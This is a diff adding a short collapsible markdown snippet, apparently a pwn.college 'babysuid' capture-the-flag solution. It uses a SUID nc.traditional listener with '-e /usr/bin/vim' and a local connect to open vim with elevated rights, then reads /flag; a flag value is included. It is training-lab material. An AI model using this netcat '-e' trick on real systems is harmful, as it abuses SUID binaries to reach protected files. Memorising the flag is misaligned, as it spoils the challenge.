@@ -1,0 +1,10 @@
+<details>
+  <summary><b>nc.traditional</b></summary>
+
+```bash
+/babysuid_nc.traditional -nvlp 4444 -e '/usr/bin/vim' &
+/babysuid_nc.traditional -nv 127.0.0.1 4444
+# :e /flag
+# pwn_college{1c1332f3ac1ba0214831e8862cb94156dea8773b}
+```
+</details>
